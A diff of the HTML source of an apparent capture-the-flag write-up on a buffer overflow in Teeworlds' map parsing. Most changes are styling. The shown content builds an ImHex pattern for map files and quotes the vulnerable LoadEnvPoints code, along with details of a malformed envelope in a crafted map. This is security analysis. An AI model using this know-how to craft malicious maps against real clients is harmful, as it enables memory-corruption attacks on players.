@@ -12,9 +12,6 @@
 <link rel="canonical" href="/posts/realworldctf5-teewars/" />
 
 
-  
-
-
 
 
 <link rel="stylesheet" href="/assets/style.css">
@@ -152,30 +149,30 @@
 <h2 id="map-files">Map files<a href="#map-files" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>During this excurse we will build an <a href="https://github.com/WerWolv/ImHex">ImHex</a> pattern for easier inspection and manipulation of map files during the exploit. ImHex offers a C-like <a href="https://imhex.werwolv.net/docs/index.html">pattern language</a> to parse files, allowing the user to display and inspect binary files in a understandable, structured way. Apart from a slightly different a naming and some quality of live features, such as annotating structures with the result of functions, the main difference to C is the ability to use conditions and loops inside struct definitions.</p>
 <p>A map file starts with a header followed by an index for faster access of items and data. After that, the items are saved and the file is concluded with data. In version 4 of the map file format, the data is compressed with zlib. Because ImHex does not support zlib inflate, we won&rsquo;t look at it. But this is no problem, since the buffer overflow occurs during parsing of the EnvPoints, which are stored in an item (more about that later). As the placement of the data section is determined by the informations from the header, we should do the same to get view parity with Teeworlds. As ImHex parses the definitions from top to bottom, the following snippets must be prepended to the ones before.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CDataFile</span> {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CDataFile</span> {
 </span></span><span style="display:flex;"><span>    <span style="color:#75715e">// header
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    CDatafileHeader header;
+</span></span></span><span style="display:flex;"><span>    CDatafileHeader header;
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    <span style="color:#75715e">// index
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    CDatafileItemType m_pItemTypes[header.m_NumItemTypes];
+</span></span></span><span style="display:flex;"><span>    CDatafileItemType m_pItemTypes[header.m_NumItemTypes];
 </span></span><span style="display:flex;"><span>    s32 m_pItemOffsets[header.m_NumItems];
 </span></span><span style="display:flex;"><span>    s32 m_pDataOffsets[header.m_NumRawData];
 </span></span><span style="display:flex;"><span>    s32 m_pDataSizes[header.m_NumRawData];
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    <span style="color:#75715e">// items
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    CDatafileItem items[header.m_NumItems];
+</span></span></span><span style="display:flex;"><span>    CDatafileItem items[header.m_NumItems];
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    <span style="color:#75715e">// (zlib deflated) data
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    <span style="color:#66d9ef">u8</span> data[header.m_DataSize] <span style="color:#f92672">@</span> addressof(items) <span style="color:#f92672">+</span> header.m_ItemSize;
+</span></span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">u8</span> data[header.m_DataSize] <span style="color:#f92672">@</span> addressof(items) <span style="color:#f92672">+</span> header.m_ItemSize;
 </span></span><span style="display:flex;"><span>};
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e">// file starts at byte 0
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>CDataFile file <span style="color:#f92672">@</span> <span style="color:#ae81ff">0x00</span>;
+</span></span></span><span style="display:flex;"><span>CDataFile file <span style="color:#f92672">@</span> <span style="color:#ae81ff">0x00</span>;
 </span></span></code></pre></div><p>The header contains basic information about the map, including the version and the number of items and data entries and the total size of all items and data.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CDatafileHeader</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CDatafileHeader</span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">char</span> m_aID[<span style="color:#ae81ff">4</span>];  <span style="color:#75715e">// &#34;DATA&#34;
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    s32 m_Version;
+</span></span></span><span style="display:flex;"><span>    s32 m_Version;
 </span></span><span style="display:flex;"><span>    s32 m_Size;
 </span></span><span style="display:flex;"><span>    s32 m_Swaplen;
 </span></span><span style="display:flex;"><span>    s32 m_NumItemTypes;
@@ -185,7 +182,7 @@
 </span></span><span style="display:flex;"><span>    s32 m_DataSize;
 </span></span><span style="display:flex;"><span>};
 </span></span></code></pre></div><p>The following array of item types just lists the start index and the number of items for each type present in the map. Teeworlds has 7 different item types. The relevant ones for the exploit will be the <code>Envelope</code> and the <code>Envelope_Points</code> item type. Since enums are strictly typed in ImHex and we will need the type later with only 16 bits, we will define the remaining two bytes as padding. This ignores the relevance of the last two bytes but allows us to reuse the enum later.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">enum</span> <span style="color:#a6e22e">type_id</span> : <span style="color:#a6e22e">s16</span> {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">enum</span> <span style="color:#a6e22e">type_id</span> : <span style="color:#a6e22e">s16</span> {
 </span></span><span style="display:flex;"><span>    Version <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>,
 </span></span><span style="display:flex;"><span>    Info <span style="color:#f92672">=</span> <span style="color:#ae81ff">1</span>,
 </span></span><span style="display:flex;"><span>    Image <span style="color:#f92672">=</span> <span style="color:#ae81ff">2</span>,
@@ -203,7 +200,7 @@
 </span></span><span style="display:flex;"><span>    s32 m_Num;
 </span></span><span style="display:flex;"><span>};
 </span></span></code></pre></div><p>Before looking into the different item types, let&rsquo;s have a look at their common structure. Each item starts unique identifier formed by an ID unique in the scope of that item type and it&rsquo;s type. This identifier is followed by the size of the following data. The definition of the data section illustrates the power of ImHex: depending on the type parsed earlier in the struct, we can specify different alternatives for the remaining content of the struct. By inlining the structs, we can flatten the hirachy. In addition, we will use a function to display ithe item&rsquo;s type in the pattern view&rsquo;s value column allowing us to see the item&rsquo;s type without unfolding them.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">fn</span> <span style="color:#a6e22e">show_type</span>(auto to_show) {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">fn</span> <span style="color:#a6e22e">show_type</span>(auto to_show) {
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">return</span> to_show.m_Type;
 </span></span><span style="display:flex;"><span>};
 </span></span><span style="display:flex;"><span>
@@ -235,10 +232,10 @@
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>} [[format(<span style="color:#e6db74">&#34;show_type&#34;</span>)]];
 </span></span></code></pre></div><p>Despite not needing the other item types, we will shortly define them, as this allows us to get a better overview of the map file. Furthermore, this allows us to skip the parsing of the offsets by relying on their correctnes. The following definitions are copied from Teeworlds&rsquo; <a href="https://github.com/teeworlds/teeworlds/blob/0.7.5/src/game/mapitems.h"><code>mapitems.h</code></a> and only adjusted by merging the different versions of the struct and changing their datatypes to the corresponding ones in ImHex. An explanation for the types can be found at the documentation of <a href="https://github.com/heinrich5991/libtw2/blob/master/doc/map.md">libtw2</a>, a Rust implementation for some features of Teeworlds.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CPoint</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CPoint</span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    s32 x, y; <span style="color:#75715e">// 22.10 fixed point
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>};
+</span></span></span><span style="display:flex;"><span>};
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CColor</span>
 </span></span><span style="display:flex;"><span>{
@@ -269,7 +266,7 @@
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CMapItemInfo</span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span><span style="color:#75715e">// enum { CURRENT_VERSION=1 };
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    s32 m_Version;
+</span></span></span><span style="display:flex;"><span>    s32 m_Version;
 </span></span><span style="display:flex;"><span>    s32 m_Author;
 </span></span><span style="display:flex;"><span>    s32 m_MapVersion;
 </span></span><span style="display:flex;"><span>    s32 m_Credits;
@@ -324,7 +321,7 @@
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CMapItemLayerTilemap</span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span><span style="color:#75715e">// enum { CURRENT_VERSION=4 };
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    s32 m_Version;
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    s32 m_Width;
@@ -344,7 +341,7 @@
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CMapItemLayerQuads</span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span><span style="color:#75715e">// enum { CURRENT_VERSION=2 };
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    s32 m_Version;
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    s32 m_NumQuads;
@@ -380,21 +377,21 @@
 </span></span><span style="display:flex;"><span>};
 </span></span></code></pre></div><p>With that big chunk of the file structure out of the way, let&rsquo;s have a closer look at the relevant parts: Envelopes and Envelope Points.</p>
 <p>An Envelope groups a range of points. The type of these points is defined by the number of channels. Furthermore the version of the envelope influences the parsing of the points for that envelope. Since all envelopes should have the same version, we can simply track the required point version with a global variable.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span>s32 <span style="color:#66d9ef">POINT_VERSION</span> <span style="color:#f92672">=</span> <span style="color:#ae81ff">2</span>; <span style="color:#75715e">// track point version
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span>s32 <span style="color:#66d9ef">POINT_VERSION</span> <span style="color:#f92672">=</span> <span style="color:#ae81ff">2</span>; <span style="color:#75715e">// track point version
+</span></span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CMapItemEnvelope</span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span><span style="color:#75715e">// enum { CURRENT_VERSION=3 };
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    s32 m_Version;
+</span></span></span><span style="display:flex;"><span>    s32 m_Version;
 </span></span><span style="display:flex;"><span>    s32 m_Channels;
 </span></span><span style="display:flex;"><span>    s32 m_StartPoint;
 </span></span><span style="display:flex;"><span>    s32 m_NumPoints;
 </span></span><span style="display:flex;"><span>    s32 m_aName[<span style="color:#ae81ff">8</span>];
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> (m_Version <span style="color:#f92672">!=</span> <span style="color:#ae81ff">1</span>) {   <span style="color:#75715e">// technically this should be &gt;1,
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>                            <span style="color:#75715e">// but for successfully reading the corrupted sample map
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>                            <span style="color:#75715e">// without parsing the offsets,
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>                            <span style="color:#75715e">// this change is needed to not fail
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>        s32 m_Synchronized;
+</span></span></span><span style="display:flex;"><span>                            <span style="color:#75715e">// but for successfully reading the corrupted sample map
+</span></span></span><span style="display:flex;"><span>                            <span style="color:#75715e">// without parsing the offsets,
+</span></span></span><span style="display:flex;"><span>                            <span style="color:#75715e">// this change is needed to not fail
+</span></span></span><span style="display:flex;"><span>        s32 m_Synchronized;
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> (m_Version <span style="color:#f92672">&lt;</span> <span style="color:#ae81ff">3</span>) {
 </span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">POINT_VERSION</span> <span style="color:#f92672">=</span> <span style="color:#ae81ff">1</span>;
@@ -402,44 +399,44 @@
 </span></span><span style="display:flex;"><span>};
 </span></span></code></pre></div><p>Each point has a time and a curve type. Furthermore it features 4 values which are used according to the channels value of the containing envelope. With version 2, a point is increased by 4 tangent arrays containing 4 values each.
 For getting the <code>sizeof</code> operator used in <code>CDatafileItem</code> to work, we have to define the <code>CEnvPoint</code> struct as static. This is possible, since all points have the same layout. Furthermore, the static definition optimizes the parsing of the file.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">enum</span> <span style="color:#a6e22e">curve_id</span> : <span style="color:#a6e22e">s32</span> {
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-Rust" data-lang="Rust"><span style="display:flex;"><span><span style="color:#66d9ef">enum</span> <span style="color:#a6e22e">curve_id</span> : <span style="color:#a6e22e">s32</span> {
 </span></span><span style="display:flex;"><span>    Step   <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>,      <span style="color:#75715e">// (abrupt drop at second value)
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    Linear <span style="color:#f92672">=</span> <span style="color:#ae81ff">1</span>,      <span style="color:#75715e">// (linear value change)
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    Slow   <span style="color:#f92672">=</span> <span style="color:#ae81ff">2</span>,      <span style="color:#75715e">// (first slow, later much faster value change)
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    Fast   <span style="color:#f92672">=</span> <span style="color:#ae81ff">3</span>,      <span style="color:#75715e">// (first fast, later much slower value change)
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    Smooth <span style="color:#f92672">=</span> <span style="color:#ae81ff">4</span>,      <span style="color:#75715e">// (slow, faster, then once more slow value change)
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    Bezier <span style="color:#f92672">=</span> <span style="color:#ae81ff">5</span>       <span style="color:#75715e">// (Vanilla only, very customizable curve)
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>};
+</span></span></span><span style="display:flex;"><span>    Linear <span style="color:#f92672">=</span> <span style="color:#ae81ff">1</span>,      <span style="color:#75715e">// (linear value change)
+</span></span></span><span style="display:flex;"><span>    Slow   <span style="color:#f92672">=</span> <span style="color:#ae81ff">2</span>,      <span style="color:#75715e">// (first slow, later much faster value change)
+</span></span></span><span style="display:flex;"><span>    Fast   <span style="color:#f92672">=</span> <span style="color:#ae81ff">3</span>,      <span style="color:#75715e">// (first fast, later much slower value change)
+</span></span></span><span style="display:flex;"><span>    Smooth <span style="color:#f92672">=</span> <span style="color:#ae81ff">4</span>,      <span style="color:#75715e">// (slow, faster, then once more slow value change)
+</span></span></span><span style="display:flex;"><span>    Bezier <span style="color:#f92672">=</span> <span style="color:#ae81ff">5</span>       <span style="color:#75715e">// (Vanilla only, very customizable curve)
+</span></span></span><span style="display:flex;"><span>};
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#66d9ef">struct</span> <span style="color:#a6e22e">CEnvPoint</span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>    s32 m_Time; <span style="color:#75715e">// in ms
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    curve_id m_Curvetype;
+</span></span></span><span style="display:flex;"><span>    curve_id m_Curvetype;
 </span></span><span style="display:flex;"><span>    s32 m_aValues[<span style="color:#ae81ff">4</span>]; <span style="color:#75715e">// 1-4 depending on envelope (22.10 fixed point)
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> (<span style="color:#66d9ef">POINT_VERSION</span> <span style="color:#f92672">&gt;</span> <span style="color:#ae81ff">1</span>) {
 </span></span><span style="display:flex;"><span>        <span style="color:#75715e">// bezier curve only
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>        <span style="color:#75715e">// dx in ms and dy as 22.10 fxp
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>        s32 m_aInTangentdx[<span style="color:#ae81ff">4</span>];
+</span></span></span><span style="display:flex;"><span>        <span style="color:#75715e">// dx in ms and dy as 22.10 fxp
+</span></span></span><span style="display:flex;"><span>        s32 m_aInTangentdx[<span style="color:#ae81ff">4</span>];
 </span></span><span style="display:flex;"><span>        s32 m_aInTangentdy[<span style="color:#ae81ff">4</span>];
 </span></span><span style="display:flex;"><span>        s32 m_aOutTangentdx[<span style="color:#ae81ff">4</span>];
 </span></span><span style="display:flex;"><span>        s32 m_aOutTangentdy[<span style="color:#ae81ff">4</span>];
 </span></span><span style="display:flex;"><span>    }
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>    <span style="color:#75715e">//bool operator&lt;(const CEnvPoint&amp; other) const { return m_Time &lt; other.m_Time; }
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>} [[<span style="color:#66d9ef">static</span>]];
+</span></span></span><span style="display:flex;"><span>} [[<span style="color:#66d9ef">static</span>]];
 </span></span></code></pre></div><p>With these information we can take a closer look at the provided map and it&rsquo;s effect on Teeworlds.
-<img alt="Screenshot of the pattern data in ImHex" src="/img/realworldctf5-teewars-pattern_data.png">
+<img src="/img/realworldctf5-teewars-pattern_data.png" alt="Screenshot of the pattern data in ImHex">
 It features 27 items from which 6 are envelopes. All envelopes except the one with ID 1 are version 3 and fulfill the relevant constraints. The envelope with ID 1 has a version of -65533 (0xffff0003) and features 2 points with 65535 channels each.</p>
 <p>Since we now know the map file, let&rsquo;s have a closer look at the broken part of the parsing.</p>
 <h2 id="buffer-overflow">Buffer overflow<a href="#buffer-overflow" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>The faulty function will load all points of all envelopes from the map and return them as array. It starts by locating and loading the data of all points from the map.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> CMapLayers<span style="color:#f92672">::</span>LoadEnvPoints(<span style="color:#66d9ef">const</span> CLayers <span style="color:#f92672">*</span>pLayers, array<span style="color:#f92672">&lt;</span>CEnvPoint<span style="color:#f92672">&gt;&amp;</span> lEnvPoints)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> CMapLayers<span style="color:#f92672">::</span>LoadEnvPoints(<span style="color:#66d9ef">const</span> CLayers <span style="color:#f92672">*</span>pLayers, array<span style="color:#f92672">&lt;</span>CEnvPoint<span style="color:#f92672">&gt;&amp;</span> lEnvPoints)
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>	lEnvPoints.clear();
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>	<span style="color:#75715e">// get envelope points
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>	CEnvPoint <span style="color:#f92672">*</span>pPoints <span style="color:#f92672">=</span> <span style="color:#ae81ff">0x0</span>;
+</span></span></span><span style="display:flex;"><span>	CEnvPoint <span style="color:#f92672">*</span>pPoints <span style="color:#f92672">=</span> <span style="color:#ae81ff">0x0</span>;
 </span></span><span style="display:flex;"><span>	{
 </span></span><span style="display:flex;"><span>		<span style="color:#66d9ef">int</span> Start, Num;
 </span></span><span style="display:flex;"><span>		pLayers<span style="color:#f92672">-&gt;</span>Map()<span style="color:#f92672">-&gt;</span>GetType(MAPITEMTYPE_ENVPOINTS, <span style="color:#f92672">&amp;</span>Start, <span style="color:#f92672">&amp;</span>Num);
@@ -450,35 +447,35 @@ It features 27 items from which 6 are envelopes. All envelopes except the one wi
 </span></span><span style="display:flex;"><span>		pPoints <span style="color:#f92672">=</span> (CEnvPoint <span style="color:#f92672">*</span>)pLayers<span style="color:#f92672">-&gt;</span>Map()<span style="color:#f92672">-&gt;</span>GetItem(Start, <span style="color:#ae81ff">0</span>, <span style="color:#ae81ff">0</span>);
 </span></span><span style="display:flex;"><span>	}
 </span></span></code></pre></div><p>As next step, it requests the number of envelopes from the index.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>	<span style="color:#75715e">// get envelopes
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>	<span style="color:#66d9ef">int</span> Start, Num;
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>	<span style="color:#75715e">// get envelopes
+</span></span></span><span style="display:flex;"><span>	<span style="color:#66d9ef">int</span> Start, Num;
 </span></span><span style="display:flex;"><span>	pLayers<span style="color:#f92672">-&gt;</span>Map()<span style="color:#f92672">-&gt;</span>GetType(MAPITEMTYPE_ENVELOPE, <span style="color:#f92672">&amp;</span>Start, <span style="color:#f92672">&amp;</span>Num);
 </span></span><span style="display:flex;"><span>	<span style="color:#66d9ef">if</span>(<span style="color:#f92672">!</span>Num)
 </span></span><span style="display:flex;"><span>		<span style="color:#66d9ef">return</span>;
 </span></span></code></pre></div><p>After this preparations the interesting part of the function starts. The function will loop over all envelopes and parses them.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>	<span style="color:#66d9ef">for</span>(<span style="color:#66d9ef">int</span> env <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; env <span style="color:#f92672">&lt;</span> Num; env<span style="color:#f92672">++</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>	<span style="color:#66d9ef">for</span>(<span style="color:#66d9ef">int</span> env <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; env <span style="color:#f92672">&lt;</span> Num; env<span style="color:#f92672">++</span>)
 </span></span><span style="display:flex;"><span>	{
 </span></span><span style="display:flex;"><span>		CMapItemEnvelope <span style="color:#f92672">*</span>pItem <span style="color:#f92672">=</span> (CMapItemEnvelope <span style="color:#f92672">*</span>)pLayers<span style="color:#f92672">-&gt;</span>Map()<span style="color:#f92672">-&gt;</span>GetItem(Start<span style="color:#f92672">+</span>env, <span style="color:#ae81ff">0</span>, <span style="color:#ae81ff">0</span>);
 </span></span></code></pre></div><p>If the envelope has version 3 or above, it&rsquo;s points are already saved in version 2 and can be read directly from file.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>		<span style="color:#66d9ef">if</span>(pItem<span style="color:#f92672">-&gt;</span>m_Version <span style="color:#f92672">&gt;=</span> <span style="color:#ae81ff">3</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>		<span style="color:#66d9ef">if</span>(pItem<span style="color:#f92672">-&gt;</span>m_Version <span style="color:#f92672">&gt;=</span> <span style="color:#ae81ff">3</span>)
 </span></span><span style="display:flex;"><span>		{
 </span></span><span style="display:flex;"><span>			<span style="color:#66d9ef">for</span>(<span style="color:#66d9ef">int</span> i <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; i <span style="color:#f92672">&lt;</span> pItem<span style="color:#f92672">-&gt;</span>m_NumPoints; i<span style="color:#f92672">++</span>)
 </span></span><span style="display:flex;"><span>				lEnvPoints.add(pPoints[i <span style="color:#f92672">+</span> pItem<span style="color:#f92672">-&gt;</span>m_StartPoint]);
 </span></span><span style="display:flex;"><span>		}
 </span></span></code></pre></div><p>Envelopes with lower versions will use the old point format, lacking the tangent arrays. To have all points in the new format, they are converted to the new format. Due to the nature of the pointer arithmetic in C and C++ and the used parsing of the entire file region as points of the old version, all points have to have the same version or the points of the old format have to come first, leaving a hole between the different versions or requiring overlapping indices.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>		<span style="color:#66d9ef">else</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-cpp" data-lang="cpp"><span style="display:flex;"><span>		<span style="color:#66d9ef">else</span>
 </span></span><span style="display:flex;"><span>		{
 </span></span><span style="display:flex;"><span>			<span style="color:#75715e">// backwards compatibility
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>			<span style="color:#66d9ef">for</span>(<span style="color:#66d9ef">int</span> i <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; i <span style="color:#f92672">&lt;</span> pItem<span style="color:#f92672">-&gt;</span>m_NumPoints; i<span style="color:#f92672">++</span>)
+</span></span></span><span style="display:flex;"><span>			<span style="color:#66d9ef">for</span>(<span style="color:#66d9ef">int</span> i <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>; i <span style="color:#f92672">&lt;</span> pItem<span style="color:#f92672">-&gt;</span>m_NumPoints; i<span style="color:#f92672">++</span>)
 </span></span><span style="display:flex;"><span>			{
 </span></span><span style="display:flex;"><span>				<span style="color:#75715e">// convert CEnvPoint_v1 -&gt; CEnvPoint
-</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>				CEnvPoint_v1 <span style="color:#f92672">*</span>pEnvPoint_v1 <span style="color:#f92672">=</span> <span style="color:#f92672">&amp;</span>((CEnvPoint_v1 <span style="color:#f92672">*</span>)pPoints)[i <span style="color:#f92672">+</span> pItem<span style="color:#f92672">-&gt;</span>m_StartPoint];
+</span></span></span><span style="display:flex;"><span>				CEnvPoint_v1 <span style="color:#f92672">*</span>pEnvPoint_v1 <span style="color:#f92672">=</span> <span style="color:#f92672">&amp;</span>((CEnvPoint_v1 <span style="color:#f92672">*</span>)pPoints)[i <span style="color:#f92672">+</span> pItem<span style="color:#f92672">-&gt;</span>m_StartPoint];
 </span></span><span style="display:flex;"><span>				CEnvPoint p;
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>				p.m_Time <span style="color:#f92672">=</span> pEnvPoint_v1<span style="color:#f92672">-&gt;</span>m_Time;
